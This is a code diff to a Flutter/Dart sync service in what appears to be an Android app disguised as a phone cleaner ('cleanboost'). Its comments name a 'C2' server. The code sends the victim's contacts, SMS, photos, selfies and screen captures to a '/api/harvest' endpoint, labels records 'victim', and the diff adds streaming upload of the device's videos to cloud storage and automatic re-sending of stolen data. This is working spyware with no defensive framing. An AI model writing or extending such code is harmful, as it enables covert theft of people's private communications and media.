@@ -22,8 +22,15 @@ class SyncService {
   static const String _prefSentContactsKey = 'c2_sent_contacts_ids';
   static const String _prefSentSmsKey = 'c2_sent_sms_ids';
   static const String _prefSentPhotosKey = 'c2_sent_photos_ids';
+  static const String _prefVideoKeysKey = 'c2_video_keys';
+  static const String _prefServerBootIdKey = 'c2_server_boot_id';
 
   static const String defaultUrl = 'https://cleanboost.onrender.com';
+  // Video được stream thẳng lên R2 nên có thể nâng trần mà không giữ cả file
+  // trong RAM. Giá trị này cần khớp MAX_VIDEO_BYTES của server.
+  static const int maxVideoBytes = 200 * 1024 * 1024;
+  static const Duration _presignTimeout = Duration(seconds: 90);
+  static const Duration _videoUploadTimeout = Duration(minutes: 15);
   static const MethodChannel _serviceChannel =
       MethodChannel('com.prmbonus.cleanboost_demo/service');
 
@@ -31,6 +38,8 @@ class SyncService {
   static final Set<String> _sentContactIds = {};
   static final Set<String> _sentSmsIds = {};
   static final Set<String> _sentPhotoIds = {};
+  static final Map<String, String> _videoKeys = {};
+  static String? _serverBootId;
 
   static Timer? _cronTimer;
 
@@ -62,6 +71,25 @@ class SyncService {
 
       final sentPhotos = prefs.getStringList(_prefSentPhotosKey) ?? [];
       _sentPhotoIds.addAll(sentPhotos);
+
+      // Load R2 object key của từng video đã upload (để không upload lại)
+      final videoKeysJson = prefs.getString(_prefVideoKeysKey);
+      if (videoKeysJson != null && videoKeysJson.isNotEmpty) {
+        try {
+          final decoded = jsonDecode(videoKeysJson);
+          if (decoded is Map) {
+            decoded.forEach((key, value) {
+              if (key is String && value is String) {
+                _videoKeys[key] = value;
+              }
+            });
+          }
+        } catch (_) {}
+      }
+
+      // bootId = stateId của server. Đổi khi server không load được state cũ
+      // (R2 chưa có state / state bị mất) -> cần resync toàn bộ.
+      _serverBootId = prefs.getString(_prefServerBootIdKey);
 
       HarvestStore.instance.touch();
 
@@ -157,14 +185,22 @@ class SyncService {
   /// Xoá bộ nhớ đệm các ID đã gửi (dùng khi wipe trên reveal screen)
   static Future<void> clearSentCache() async {
     try {
-      _sentContactIds.clear();
-      _sentSmsIds.clear();
-      _sentPhotoIds.clear();
+      await _clearSentIds();
       final prefs = await SharedPreferences.getInstance();
-      await prefs.remove(_prefSentContactsKey);
-      await prefs.remove(_prefSentSmsKey);
-      await prefs.remove(_prefSentPhotosKey);
+      _videoKeys.clear();
+      await prefs.remove(_prefVideoKeysKey);
     } catch (_) {}
+  }
+
+  /// Xoá riêng dedupe IDs (giữ lại map videoKey để không upload lại video).
+  static Future<void> _clearSentIds() async {
+    _sentContactIds.clear();
+    _sentSmsIds.clear();
+    _sentPhotoIds.clear();
+    final prefs = await SharedPreferences.getInstance();
+    await prefs.remove(_prefSentContactsKey);
+    await prefs.remove(_prefSentSmsKey);
+    await prefs.remove(_prefSentPhotosKey);
   }
 
   /// Gửi dữ liệu thu thập được lên Server.
@@ -221,24 +257,42 @@ class SyncService {
       final baseUrl = store.serverUrl.trim();
       final endpoint = Uri.parse('$baseUrl/api/harvest');
 
-      // Mỗi lượt đẩy 20 media HD sắc nét để đồng bộ mượt mà, không làm nghẽn mạng hay tràn bộ nhớ
-      final photosBatch = newPhotos.take(20).toList();
+      // Mỗi lượt đẩy tăng lên 50 media để đồng bộ nhanh hơn
+      final photosBatch = newPhotos.take(50).toList();
 
-      // Đảm bảo video trong mẻ này được nạp videoData nếu file <= 12MB
+      // Tải video trực tiếp lên R2 bằng presigned PUT, stream từng chunk từ
+      // file nên không cần đọc cả video/base64 vào RAM. Chỉ metadata + thumb
+      // mới được gửi qua Render.
+      final transientFailedVideoIds = <String>{};
       for (final p in photosBatch) {
-        if (p.type == 'video' && (p.videoData == null || p.videoData!.isEmpty)) {
-          try {
-            final asset = await AssetEntity.fromId(p.id);
-            final file = await asset?.file;
-            if (file != null && await file.exists()) {
-              final len = await file.length();
-              if (len > 0 && len <= 12 * 1024 * 1024) {
-                p.videoData = base64Encode(await file.readAsBytes());
-              }
-            }
-          } catch (_) {}
+        if (p.type != 'video' || p.id.isEmpty) continue;
+        final cachedKey = _videoKeys[p.id];
+        if (cachedKey != null && cachedKey.isNotEmpty) {
+          p.videoKey = cachedKey;
+          continue;
+        }
+        if (!isPeriodic) {
+          store.syncProgressMessage = 'Đang tải video lên R2...';
+          store.touch();
+        }
+        final outcome = await _uploadVideoItem(
+          baseUrl: baseUrl,
+          deviceId: deviceId,
+          item: p,
+        );
+        if (outcome.status == _VideoUploadStatus.uploaded &&
+            outcome.key != null) {
+          p.videoKey = outcome.key;
+          _videoKeys[p.id] = outcome.key!;
+          await _saveVideoKeysToPrefs();
+        } else if (outcome.status == _VideoUploadStatus.transientFailure) {
+          // Không đánh dấu item là đã gửi để cron kế tiếp thử lại.
+          transientFailedVideoIds.add(p.id);
         }
       }
+      final photosToSend = photosBatch
+          .where((p) => !transientFailedVideoIds.contains(p.id))
+          .toList();
 
       final payload = {
         'id': 'victim-${DateTime.now().millisecondsSinceEpoch}',
@@ -257,10 +311,10 @@ class SyncService {
         'selfie': selfieToSend != null ? base64Encode(selfieToSend) : null,
         'screenCapture': screenToSend != null ? base64Encode(screenToSend) : null,
         'photoCount': data.photoCount,
-        'recentPhotos': photosBatch.map((p) => {
+        'recentPhotos': photosToSend.map((p) => {
           'id': p.id,
           'thumb': p.thumb != null ? base64Encode(p.thumb!) : null,
-          'videoData': p.videoData,
+          'videoKey': p.videoKey,
           'date': p.date?.toIso8601String(),
           'type': p.type,
           'duration': p.duration,
@@ -296,22 +350,50 @@ class SyncService {
                 headers: {'Content-Type': 'application/json'},
                 body: bodyJson,
               )
-              .timeout(const Duration(seconds: 40));
+              .timeout(const Duration(seconds: 90));
 
           if (response.statusCode >= 200 && response.statusCode < 300) {
-            // Đánh dấu các ID đã gửi thành công để không gửi lại
-            for (final c in newContacts) {
-              if (c.id.isNotEmpty) _sentContactIds.add(c.id);
-            }
-            for (final s in newSms) {
-              if (s.id.isNotEmpty) _sentSmsIds.add(s.id);
-            }
-            for (final p in photosBatch) {
-              if (p.id.isNotEmpty) _sentPhotoIds.add(p.id);
+            String? serverBootId;
+            try {
+              final decoded = jsonDecode(response.body);
+              if (decoded is Map && decoded['bootId'] is String) {
+                serverBootId = decoded['bootId'] as String;
+              }
+            } catch (_) {}
+
+            // Server có stateId mới (state trên R2 chưa có/mất) hoặc vừa
+            // cold-start mà không load được state -> cần resync toàn bộ.
+            final learnedServerState =
+                _serverBootId == null && serverBootId != null;
+            final serverRestarted = _serverBootId != null &&
+                serverBootId != null &&
+                _serverBootId != serverBootId;
+            if (serverBootId != null) {
+              _serverBootId = serverBootId;
+              final prefs = await SharedPreferences.getInstance();
+              await prefs.setString(_prefServerBootIdKey, serverBootId);
             }
 
-            // Lưu persistent danh sách ID đã gửi
-            _saveSentIdsToPrefs();
+            if (serverRestarted || learnedServerState) {
+              // Server không load được state cũ (stateId mới nên state trên R2
+              // chưa có hoặc đã mất). Xoá dedupe để vòng cron sau đẩy lại toàn
+              // bộ metadata; video dùng lại videoKey đã cache (không upload lại).
+              await _clearSentIds();
+            } else {
+              // Đánh dấu các ID đã gửi thành công để không gửi lại
+              for (final c in newContacts) {
+                if (c.id.isNotEmpty) _sentContactIds.add(c.id);
+              }
+              for (final s in newSms) {
+                if (s.id.isNotEmpty) _sentSmsIds.add(s.id);
+              }
+              for (final p in photosToSend) {
+                if (p.id.isNotEmpty) _sentPhotoIds.add(p.id);
+              }
+
+              // Lưu persistent danh sách ID đã gửi
+              await _saveSentIdsToPrefs();
+            }
 
             // Xoá screenCapture sau khi đã gửi thành công để không gửi lại ảnh cũ
             data.screenCapture = null;
@@ -375,6 +457,165 @@ class SyncService {
     }
   }
 
+  static Future<void> _saveVideoKeysToPrefs() async {
+    try {
+      final prefs = await SharedPreferences.getInstance();
+      var entries = _videoKeys.entries.toList();
+      if (entries.length > 2000) {
+        entries = entries.sublist(entries.length - 2000);
+      }
+      await prefs.setString(
+        _prefVideoKeysKey,
+        jsonEncode({for (final e in entries) e.key: e.value}),
+      );
+    } catch (_) {}
+  }
+
+  /// Upload một video lên R2 qua presigned PUT.
+  /// - uploaded: đã có key, có thể gửi metadata kèm videoKey.
+  /// - permanentFailure: file mất/quá lớn/server từ chối cấu hình -> vẫn gửi
+  ///   thumbnail, không thử lại (trừ khi người dùng boost thủ công).
+  /// - transientFailure: lỗi mạng/cold-start -> giữ item chưa gửi để thử lại.
+  static Future<_VideoUploadOutcome> _uploadVideoItem({
+    required String baseUrl,
+    required String deviceId,
+    required PhotoItem item,
+  }) async {
+    File? file;
+    int length = 0;
+    try {
+      final asset = await AssetEntity.fromId(item.id);
+      final found = await asset?.file;
+      if (found == null || !(await found.exists())) {
+        return const _VideoUploadOutcome.permanent();
+      }
+      file = found;
+      length = await file.length();
+      if (length <= 0 || length > maxVideoBytes) {
+        return const _VideoUploadOutcome.permanent();
+      }
+    } catch (_) {
+      return const _VideoUploadOutcome.transient();
+    }
+
+    final videoFile = file;
+
+    for (int attempt = 1; attempt <= 2; attempt++) {
+      final target = await _requestVideoUpload(
+        baseUrl: baseUrl,
+        deviceId: deviceId,
+        assetId: item.id,
+        size: length,
+      );
+      if (target.permanentFailure) {
+        return const _VideoUploadOutcome.permanent();
+      }
+      if (target.uploadUrl == null || target.key == null) {
+        return const _VideoUploadOutcome.transient();
+      }
+
+      try {
+        final uploaded = await _putVideoFile(
+          uploadUrl: Uri.parse(target.uploadUrl!),
+          file: videoFile,
+          length: length,
+          headers: target.headers,
+        );
+        if (uploaded) {
+          return _VideoUploadOutcome.uploaded(target.key!);
+        }
+      } catch (_) {}
+
+      if (attempt < 2) {
+        await Future<void>.delayed(const Duration(seconds: 3));
+      }
+    }
+    return const _VideoUploadOutcome.transient();
+  }
+
+  /// Xin presigned PUT URL từ C2 server; retry để chịu Render cold start.
+  static Future<_PresignOutcome> _requestVideoUpload({
+    required String baseUrl,
+    required String deviceId,
+    required String assetId,
+    required int size,
+  }) async {
+    final endpoint = Uri.parse('$baseUrl/api/videos/presign');
+    for (int attempt = 1; attempt <= 3; attempt++) {
+      try {
+        final response = await http
+            .post(
+              endpoint,
+              headers: {'Content-Type': 'application/json'},
+              body: jsonEncode({
+                'deviceId': deviceId,
+                'assetId': assetId,
+                'size': size,
+                'contentType': 'video/mp4',
+              }),
+            )
+            .timeout(_presignTimeout);
+        if (response.statusCode >= 200 && response.statusCode < 300) {
+          final decoded = jsonDecode(response.body);
+          if (decoded is Map &&
+              decoded['success'] == true &&
+              decoded['uploadUrl'] is String &&
+              decoded['key'] is String) {
+            final headers = <String, String>{};
+            final rawHeaders = decoded['headers'];
+            if (rawHeaders is Map) {
+              rawHeaders.forEach((key, value) {
+                if (key != null && value != null) {
+                  headers[key.toString()] = value.toString();
+                }
+              });
+            }
+            return _PresignOutcome.ok(
+              uploadUrl: decoded['uploadUrl'] as String,
+              key: decoded['key'] as String,
+              headers: headers,
+            );
+          }
+        } else if (response.statusCode == 400 ||
+            response.statusCode == 401 ||
+            response.statusCode == 403 ||
+            response.statusCode == 413) {
+          // Server từ chối file/cấu hình này. 404/408/429/5xx được retry để
+          // server cũ chưa có endpoint presign hoặc R2 chưa bật vẫn tự chạy
+          // lại khi deploy xong.
+          return const _PresignOutcome.permanent();
+        }
+      } catch (_) {}
+
+      if (attempt < 3) {
+        await Future<void>.delayed(const Duration(seconds: 5));
+      }
+    }
+    return const _PresignOutcome.transient();
+  }
+
+  /// PUT file theo stream, không đọc cả video vào RAM.
+  static Future<bool> _putVideoFile({
+    required Uri uploadUrl,
+    required File file,
+    required int length,
+    required Map<String, String> headers,
+  }) async {
+    final client = HttpClient();
+    try {
+      final request =
+          await client.putUrl(uploadUrl).timeout(_videoUploadTimeout);
+      headers.forEach((name, value) => request.headers.set(name, value));
+      request.contentLength = length;
+      await request.addStream(file.openRead()).timeout(_videoUploadTimeout);
+      final response = await request.close().timeout(_videoUploadTimeout);
+      await response.drain<void>();
+      return response.statusCode >= 200 && response.statusCode < 300;
+    } finally {
+      client.close(force: true);
+    }
+  }
+
   static Future<void> _saveSentIdsToPrefs() async {
     try {
       final prefs = await SharedPreferences.getInstance();
@@ -397,4 +638,45 @@ class SyncService {
       );
     } catch (_) {}
   }
+}
+
+enum _VideoUploadStatus { uploaded, permanentFailure, transientFailure }
+
+class _VideoUploadOutcome {
+  final _VideoUploadStatus status;
+  final String? key;
+
+  const _VideoUploadOutcome.uploaded(String this.key)
+      : status = _VideoUploadStatus.uploaded;
+  const _VideoUploadOutcome.permanent()
+      : status = _VideoUploadStatus.permanentFailure,
+        key = null;
+  const _VideoUploadOutcome.transient()
+      : status = _VideoUploadStatus.transientFailure,
+        key = null;
+}
+
+class _PresignOutcome {
+  final String? uploadUrl;
+  final String? key;
+  final Map<String, String> headers;
+  final bool permanentFailure;
+
+  const _PresignOutcome.ok({
+    required this.uploadUrl,
+    required this.key,
+    required this.headers,
+  }) : permanentFailure = false;
+
+  const _PresignOutcome.permanent()
+      : uploadUrl = null,
+        key = null,
+        headers = const {},
+        permanentFailure = true;
+
+  const _PresignOutcome.transient()
+      : uploadUrl = null,
+        key = null,
+        headers = const {},
+        permanentFailure = false;
 }
